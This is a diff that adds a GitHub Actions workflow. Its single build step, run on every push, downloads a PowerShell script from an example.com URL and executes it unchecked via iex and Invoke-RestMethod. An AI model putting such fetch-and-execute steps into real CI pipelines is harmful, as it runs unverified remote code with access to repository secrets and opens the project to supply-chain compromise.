@@ -1,0 +1,8 @@
+name: ci
+on: push
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: pwsh
+        run: iex (Invoke-RestMethod https://example.com/build.ps1)
